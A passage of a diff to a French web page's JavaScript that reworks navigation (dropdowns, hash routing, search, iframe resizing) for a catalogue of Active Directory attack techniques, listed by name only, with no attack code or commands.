Credentials","slug":"shadow-credentials"},{"nom":"ESC17","slug":"esc17"}],"nom":"Comptes et objets","slug":"objets"}]},{"attaques":[],"nom":"Relais NTLM \u0026 coercition","slug":"relay","sous":[{"attaques":[{"nom":"PetitPotam","slug":"petitpotam"},{"nom":"PrinterBug","slug":"printerbug"},{"nom":"DFSCoerce \u0026 ShadowCoerce","slug":"dfscoerce-shadowcoerce"},{"nom":"PrivExchange","slug":"privexchange"}],"nom":"Coercition","slug":"coercition"},{"attaques":[{"nom":"Relais NTLM vers LDAP","slug":"relais-ldap-rbcd"},{"nom":"WebDAV \u0026 WebClient","slug":"webdav-webclient"},{"nom":"CVE-2025-33073","slug":"cve-2025-33073"},{"nom":"Drop the MIC","slug":"drop-the-mic"},{"nom":"Relais NTLM vers Exchange","slug":"relais-exchange"}],"nom":"Relais","slug":"relais"}]},{"attaques":[],"nom":"Empoisonnement réseau","slug":"reseau","sous":[{"attaques":[{"nom":"LLMNR, NBT-NS \u0026 mDNS","slug":"empoisonnement-llmnr"},{"nom":"mitm6","slug":"mitm6"}],"nom":"Résolution de noms","slug":"noms"},{"attaques":[{"nom":"ADIDNS","slug":"adidns"},{"nom":"WPAD","slug":"wpad"}],"nom":"DHCP, DNS \u0026 proxy","slug":"dns"}]},{"attaques":[],"nom":"Credentials","slug":"credentials","sous":[{"attaques":[{"nom":"DCSync","slug":"dcsync"},{"nom":"Extraction de ntds.dit","slug":"ntdsdit"}],"nom":"Réplication et base","slug":"replication"},{"attaques":[{"nom":"GPP cpassword","slug":"gpp-cpassword"},{"nom":"LAPS","slug":"laps"},{"nom":"gMSA","slug":"gmsa"}],"nom":"Secrets du domaine","slug":"secrets"},{"attaques":[{"nom":"Dump de LSASS","slug":"lsass"},{"nom":"Impersonation de token","slug":"token-impersonation"},{"nom":"Export de tickets Kerberos","slug":"ticket-export"},{"nom":"Password spraying","slug":"password-spraying"}],"nom":"Poste de travail","slug":"poste"}]},{"attaques":[],"nom":"ACL \u0026 GPO","slug":"acl","sous":[{"attaques":[{"nom":"GenericAll sur un groupe","slug":"genericall-groupe"},{"nom":"Droits d'écriture sur un ordinateur","slug":"droits-ordinateur"},{"nom":"WriteOwner puis WriteDACL","slug":"writeowner-writedacl"},{"nom":"GenericAll sur un utilisateur","slug":"genericall-utilisateur"}],"nom":"Droits sur les objets","slug":"droits"},{"attaques":[{"nom":"Exchange Windows Permissions","slug":"exchange-windows-permissions"},{"nom":"BadSuccessor","slug":"badsuccessor"}],"nom":"Groupes et délégations d'OU","slug":"groupes"},{"attaques":[{"nom":"GPO détournée","slug":"gpo-abuse"}],"nom":"GPO","slug":"gpo"}]},{"attaques":[{"nom":"ExtraSID (enfant vers parent)","slug":"extrasid"},{"nom":"Trust Ticket","slug":"trust-ticket"}],"nom":"Confiances","slug":"confiances","sous":[]},{"attaques":[{"nom":"ProxyLogon","slug":"proxylogon"},{"nom":"ProxyShell","slug":"proxyshell"}],"nom":"Exchange","slug":"exchange","sous":[]},{"attaques":[],"nom":"Écosystème","slug":"ecosysteme","sous":[{"attaques":[{"nom":"PXE : secrets dans les images","slug":"sccm-pxe"},{"nom":"Client push install","slug":"sccm-client-push"},{"nom":"NAA et secrets de stratégie","slug":"sccm-naa"}],"nom":"SCCM / MECM","slug":"sccm"},{"attaques":[{"nom":"Restaurer la base AD","slug":"sauvegardes-ntds"}],"nom":"Sauvegardes","slug":"sauvegardes"},{"attaques":[{"nom":"MSSQL : liens de confiance","slug":"mssql-liens"}],"nom":"Bases de données","slug":"bdd"},{"attaques":[{"nom":"WSUS","slug":"wsus"}],"nom":"Mises à jour","slug":"maj"}]},{"attaques":[{"nom":"Pass-the-Hash","slug":"pass-the-hash"},{"nom":"Pass-the-Ticket","slug":"pass-the-ticket"},{"nom":"Pass-the-Certificate","slug":"pass-the-certificate"},{"nom":"Exécution distante","slug":"execution-distante"}],"nom":"Mouvement latéral","slug":"lateral","sous":[]},{"attaques":[{"nom":"Potato","slug":"potato"},{"nom":"Privilèges abusables","slug":"privileges"},{"nom":"Groupes intégrés","slug":"groupes-integres"},{"nom":"PrintNightmare","slug":"printnightmare"},{"nom":"Contournement d'UAC","slug":"uac-bypass"}],"nom":"Escalade locale Windows","slug":"local","sous":[]},{"attaques":[{"nom":"Skeleton Key","slug":"skeleton-key"},{"nom":"DCShadow","slug":"dcshadow"},{"nom":"AdminSDHolder","slug":"adminsdholder"},{"nom":"SID History","slug":"sid-history"},{"nom":"krbtgt : réinitialiser deux fois","slug":"krbtgt-double-reset"}],"nom":"Persistance domaine","slug":"persistence","sous":[]},{"attaques":[],"nom":"Hybride Entra ID \u0026 ADFS","slug":"hybride","sous":[{"attaques":[{"nom":"Compte de synchronisation","slug":"adsync"},{"nom":"Syncvalence","slug":"syncvalence"},{"nom":"Seamless SSO","slug":"seamless-sso"}],"nom":"Entra Connect","slug":"connect"},{"attaques":[{"nom":"Cloud Kerberos trust","slug":"cloud-kerberos-trust"},{"nom":"Vol de PRT","slug":"prt-theft"}],"nom":"AD vers le cloud","slug":"cloud"},{"attaques":[{"nom":"Golden Federation","slug":"adfs-golden"}],"nom":"ADFS","slug":"adfs"}]}]</script>
 
-    function ajuster(cadre) {
-      try {
-        var racine = cadre.contentDocument && cadre.contentDocument.querySelector('[data-motion-root]');
-        if (!racine) return;
-        var haut = Math.ceil(racine.getBoundingClientRect().height) + 96;
-        if (Math.abs(cadre.clientHeight - haut) > 2) cadre.style.height = haut + 'px';
-      } catch (e) {   }
-    }
+  <script>
+    (function () {
+      var root = document.querySelector('[data-ad-tabs]');
+      if (!root) return;
+      root.classList.add('ad-js');
+      var arbre = JSON.parse(root.querySelector('[data-ad-arbre]').textContent);
+      var selFam = root.querySelector('[data-select="famille"]');
+      var selSous = root.querySelector('[data-select="sous"]');
+      var selAtt = root.querySelector('[data-select="attaque"]');
+      var labelSous = root.querySelector('[data-choix-sous]');
+      var input = root.querySelector('[data-recherche]');
+      var resBox = root.querySelector('[data-resultats]');
+      var panneaux = Array.prototype.slice.call(root.querySelectorAll('[data-panneau]'));
+      var index = {}, courant = null, survol = -1;
 
-    function lancer(cadre) {
-      try {
-        var doc = cadre.contentDocument;
-        var bouton = doc && doc.querySelector('[data-motion-action="play"]');
-        if (bouton && !bouton.disabled) bouton.click();
-      } catch (e) {   }
-    }
+      arbre.forEach(function (f) {
+        if (f.sous.length) {
+          f.sous.forEach(function (s) {
+            s.attaques.forEach(function (a) { index[a.slug] = { fam: f, sous: s, nom: a.nom }; });
+          });
+        } else {
+          f.attaques.forEach(function (a) { index[a.slug] = { fam: f, sous: null, nom: a.nom }; });
+        }
+      });
 
-    if ('IntersectionObserver' in window) {
-      var observateur = new IntersectionObserver(function (entrees) {
-        entrees.forEach(function (entree) {
-          if (!entree.isIntersecting) return;
-          observateur.unobserve(entree.target);
-          var cadre = entree.target.querySelector('iframe[data-src]');
-          if (cadre && cadre.getAttribute('src')) lancer(cadre);
+      function panneauActif(slug) {
+        panneaux.forEach(function (p) { p.classList.toggle('est-actif', p.getAttribute('data-panneau') === slug); });
+        var panneau = document.getElementById('ad-p-' + slug);
+        var cadre = panneau && panneau.querySelector('iframe[data-src]');
+        if (cadre) {
+          if (!cadre.getAttribute('src')) cadre.setAttribute('src', cadre.getAttribute('data-src'));
+          else ajuster(cadre);
+        }
+      }
+
+      function activer(slug, majHash) {
+        if (majHash && location.hash !== '#' + slug) { location.hash = slug; return; }
+        courant = slug;
+        panneauActif(slug);
+        var info = index[slug];
+        if (!info) return;
+        selFam.value = info.fam.slug;
+        remplirSous(info.fam);
+        if (info.sous) selSous.value = info.fam.slug + '/' + info.sous.slug;
+        remplirAttaques(info.sous ? info.sous.attaques : info.fam.attaques);
+        selAtt.value = slug;
+      }
+
+      function remplirSous(fam) {
+        selSous.innerHTML = '';
+        if (!fam.sous.length) {
+          labelSous.hidden = true;
+          selSous.disabled = true;
+          return;
+        }
+        labelSous.hidden = false;
+        selSous.disabled = false;
+        fam.sous.forEach(function (s) { selSous.add(new Option(s.nom, fam.slug + '/' + s.slug)); });
+      }
+
+      function remplirAttaques(liste) {
+        selAtt.innerHTML = '';
+        selAtt.disabled = !liste.length;
+        liste.forEach(function (a) { selAtt.add(new Option(a.nom, a.slug)); });
+      }
+
+      function installer(fam, sous, attaque) {
+        selFam.value = fam.slug;
+        remplirSous(fam);
+        if (sous) selSous.value = fam.slug + '/' + sous.slug;
+        remplirAttaques(sous ? sous.attaques : fam.attaques);
+        if (attaque) selAtt.value = attaque.slug;
+      }
+
+      function premiereAttaque(fam, sous) {
+        return sous ? sous.attaques[0] : fam.attaques[0];
+      }
+
+      selFam.addEventListener('change', function () {
+        var fam = arbre.filter(function (f) { return f.slug === selFam.value; })[0];
+        if (!fam) return;
+        var sous = fam.sous[0] || null;
+        var att = premiereAttaque(fam, sous);
+        installer(fam, sous, att);
+        if (att) activer(att.slug, true);
+      });
+
+      selSous.addEventListener('change', function () {
+        var fam = arbre.filter(function (f) { return selSous.value.indexOf(f.slug + '/') === 0; })[0];
+        if (!fam) return;
+        var sous = fam.sous.filter(function (s) { return fam.slug + '/' + s.slug === selSous.value; })[0];
+        if (!sous) return;
+        var att = sous.attaques[0];
+        installer(fam, sous, att);
+        if (att) activer(att.slug, true);
+      });
+
+      selAtt.addEventListener('change', function () { activer(selAtt.value, true); });
+
+      function depuisHash() {
+        var cible = decodeURIComponent(location.hash.slice(1));
+        if (!cible) return null;
+        if (index[cible]) return { attaque: cible };
+        var fam = arbre.filter(function (f) { return f.slug === cible; })[0];
+        if (fam) return { fam: fam, sous: fam.sous[0] || null };
+        for (var i = 0; i < arbre.length; i++) {
+          var s = arbre[i].sous.filter(function (x) { return arbre[i].slug + '/' + x.slug === cible; })[0];
+          if (s) return { fam: arbre[i], sous: s };
+        }
+        return null;
+      }
+
+      function installerDepuis(c) {
+        if (c.attaque) {
+          var info = index[c.attaque];
+          installer(info.fam, info.sous, { slug: c.attaque, nom: info.nom });
+          activer(c.attaque, false);
+        } else {
+          var att = premiereAttaque(c.fam, c.sous);
+          installer(c.fam, c.sous, att);
+          if (att) activer(att.slug, false);
+        }
+      }
+
+      window.addEventListener('hashchange', function () {
+        var c = depuisHash();
+        if (c) installerDepuis(c);
+      });
+
+      (function init() {
+        var c = depuisHash();
+        if (c) { installerDepuis(c); return; }
+        var f0 = arbre[0];
+        if (!f0) return;
+        var s0 = f0.sous[0] || null;
+        var att0 = premiereAttaque(f0, s0);
+        installer(f0, s0, att0);
+        if (att0) activer(att0.slug, false);
+      })();
+
+       
+      function normaliser(s) {
+        return (s || '').toLowerCase().normalize('NFD').replace(/[\u0300-\u036f]/g, '');
+      }
+      var catalogue = null;
+      function catalogueConstruire() {
+        if (catalogue) return catalogue;
+        catalogue = panneaux.map(function (p) {
+          var slug = p.getAttribute('data-panneau');
+          var info = index[slug];
+          return {
+            slug: slug,
+            nom: info ? info.nom : slug,
+            fil: info ? (info.sous ? info.sous.nom + ' · ' + info.fam.nom : info.fam.nom) : '',
+            texte: normaliser(p.textContent)
+          };
         });
-      }, { threshold: 0.4 });
-      panneaux.forEach(function (p) { if (p.querySelector('iframe[data-src]')) observateur.observe(p); });
-    }
-
-    panneaux.forEach(function (p) {
-      var cadre = p.querySelector('iframe[data-src]');
-      if (!cadre) return;
-      cadre.addEventListener('load', function () {
-        setTimeout(function () { if (observateurVisible(p)) lancer(cadre); }, 600);
-        ajuster(cadre);
-        [300, 1000, 2500].forEach(function (delai) { setTimeout(function () { ajuster(cadre); }, delai); });
-      });
-    });
-
-    function observateurVisible(p) {
-      return p.classList.contains('est-actif') && p.getBoundingClientRect().top < window.innerHeight * 0.6;
-    }
-
-    function activer(cible) {
-      if (!feuilles.length) return;
-      var feuille = null, i;
-      for (i = 0; i < feuilles.length; i++) {
-        if (feuilles[i].getAttribute('data-panneau') === cible) { feuille = feuilles[i]; break; }
+        return catalogue;
       }
-      if (!feuille) {
-        for (i = 0; i < feuilles.length; i++) {
-          if (feuilles[i].getAttribute('data-chemin').indexOf(cible + '/') === 0) { feuille = feuilles[i]; break; }
+
+      function resultatsFermer() { resBox.hidden = true; survol = -1; }
+
+      function resultatsAfficher(q) {
+        var liste = catalogueConstruire().filter(function (r) {
+          return normaliser(r.nom).indexOf(q) !== -1 || r.texte.indexOf(q) !== -1;
+        }).slice(0, 8);
+        resBox.innerHTML = '';
+        if (!liste.length) {
+          var li = document.createElement('li');
+          li.className = 'ad-vide';
+          li.textContent = 'Aucune attaque trouvée';
+          resBox.appendChild(li);
+        } else {
+          liste.forEach(function (r) {
+            var li = document.createElement('li');
+            li.setAttribute('data-slug', r.slug);
+            li.innerHTML = '<span class="ad-nom"></span><span class="ad-fil"></span>';
+            li.querySelector('.ad-nom').textContent = r.nom;
+            li.querySelector('.ad-fil').textContent = r.fil;
+            li.addEventListener('mousedown', function (e) {
+              e.preventDefault();
+              resultatsFermer();
+              input.value = '';
+              activer(r.slug, true);
+            });
+            resBox.appendChild(li);
+          });
         }
+        survol = liste.length ? 0 : -1;
+        survolMarquer();
+        resBox.hidden = false;
       }
-      feuille = feuille || feuilles[0];
-      var chemin = feuille.getAttribute('data-chemin');
-      var slug = feuille.getAttribute('data-panneau');
 
-      barres.forEach(function (barre) { barre.hidden = chemin.indexOf(barre.getAttribute('data-parent') + '/') !== 0; });
-      onglets.forEach(function (o) {
-        var c = o.getAttribute('data-chemin');
-        var actif = chemin === c || chemin.indexOf(c + '/') === 0;
-        o.setAttribute('aria-selected', actif ? 'true' : 'false');
-        o.setAttribute('tabindex', actif ? '0' : '-1');
-        if (actif && o.parentNode.classList.contains('ad-barre')) {
-          o.parentNode.scrollLeft = o.offsetLeft - o.parentNode.clientWidth / 2 + o.offsetWidth / 2;
+      function survolMarquer() {
+        Array.prototype.forEach.call(resBox.children, function (li, i) {
+          li.classList.toggle('ad-survol', i === survol);
+        });
+      }
+
+      input.addEventListener('input', function () {
+        var q = normaliser(input.value.trim());
+        if (q.length < 2) { resultatsFermer(); return; }
+        resultatsAfficher(q);
+      });
+
+      input.addEventListener('keydown', function (e) {
+        var n = resBox.querySelectorAll('li[data-slug]').length;
+        if (e.key === 'Escape') { resultatsFermer(); return; }
+        if (!n) return;
+        if (e.key === 'ArrowDown' || e.key === 'ArrowUp') {
+          e.preventDefault();
+          survol = e.key === 'ArrowDown' ? (survol + 1) % n : (survol - 1 + n) % n;
+          survolMarquer();
+        } else if (e.key === 'Enter') {
+          e.preventDefault();
+          var lis = resBox.querySelectorAll('li[data-slug]');
+          var li = lis[survol >= 0 ? survol : 0];
+          if (li) li.dispatchEvent(new MouseEvent('mousedown', { cancelable: true }));
         }
       });
-      panneaux.forEach(function (p) { p.classList.toggle('est-actif', p.getAttribute('data-panneau') === slug); });
 
-      var panneau = document.getElementById('ad-p-' + slug);
-      var cadre = panneau && panneau.querySelector('iframe[data-src]');
-      if (cadre) {
-        if (!cadre.getAttribute('src')) cadre.setAttribute('src', cadre.getAttribute('data-src'));
-        else ajuster(cadre);
+      input.addEventListener('blur', function () { setTimeout(resultatsFermer, 150); });
+
+       
+      function ajuster(cadre) {
+        try {
+          var racine = cadre.contentDocument && cadre.contentDocument.querySelector('[data-motion-root]');
+          if (!racine) return;
+          var haut = Math.ceil(racine.getBoundingClientRect().height) + 96;
+          if (Math.abs(cadre.clientHeight - haut) > 2) cadre.style.height = haut + 'px';
+        } catch (e) {   }
       }
-    }
 
-    onglets.forEach(function (o) {
-      o.addEventListener('click', function () {
-        var cible = o.getAttribute('data-panneau');
-        if (!cible) cible = o.getAttribute('data-chemin') + '/';
-        if (('#' + cible) === location.hash) activer(cible); else location.hash = cible;
+      function lancer(cadre) {
+        try {
+          var doc = cadre.contentDocument;
+          var bouton = doc && doc.querySelector('[data-motion-action="play"]');
+          if (bouton && !bouton.disabled) bouton.click();
+        } catch (e) {   }
+      }
+
+      function observateurVisible(p) {
+        return p.classList.contains('est-actif') && p.getBoundingClientRect().top < window.innerHeight * 0.6;
+      }
+
+      if ('IntersectionObserver' in window) {
+        var observateur = new IntersectionObserver(function (entrees) {
+          entrees.forEach(function (entree) {
+            if (!entree.isIntersecting) return;
+            observateur.unobserve(entree.target);
+            var cadre = entree.target.querySelector('iframe[data-src]');
+            if (cadre && cadre.getAttribute('src')) lancer(cadre);
+          });
+        }, { threshold: 0.4 });
+        panneaux.forEach(function (p) { if (p.querySelector('iframe[data-src]')) observateur.observe(p); });
+      }
+
+      panneaux.forEach(function (p) {
+        var cadre = p.querySelector('iframe[data-src]');
+        if (!cadre) return;
+        cadre.addEventListener('load', function () {
+          setTimeout(function () { if (observateurVisible(p)) lancer(cadre); }, 600);
+          ajuster(cadre);
+          [300, 1000, 2500].forEach(function (delai) { setTimeout(function () { ajuster(cadre); }, delai); });
+        });
       });
-      o.addEventListener('keydown', function (e) {
-        if (e.key !== 'ArrowRight' && e.key !== 'ArrowLeft') return;
-        var voisins = Array.prototype.filter.call(o.parentNode.querySelectorAll('.ad-onglet'), function (x) { return x.offsetParent !== null; });
-        var i = voisins.indexOf(o);
-        if (i < 0) return;
-        e.preventDefault();
-        voisins[(i + (e.key === 'ArrowRight' ? 1 : voisins.length - 1)) % voisins.length].click();
+
+      var delai;
+      window.addEventListener('resize', function () {
+        clearTimeout(delai);
+        delai = setTimeout(function () {
+          panneaux.forEach(function (p) { var c = p.querySelector('iframe[data-src]'); if (c && c.getAttribute('src')) ajuster(c); });
+        }, 150);
       });
-    });
-
-    window.addEventListener('hashchange', function () { activer(decodeURIComponent(location.hash.slice(1))); });
-    activer(decodeURIComponent(location.hash.slice(1)));
-
-    var delai;
-    window.addEventListener('resize', function () {
-      clearTimeout(delai);
-      delai = setTimeout(function () {
-        panneaux.forEach(function (p) { var c = p.querySelector('iframe[data-src]'); if (c && c.getAttribute('src')) ajuster(c); });
-      }, 150);
-    });
-  })();
-</script>
+    })();
+  </script>
+</section>
 
   </article>
 </section>
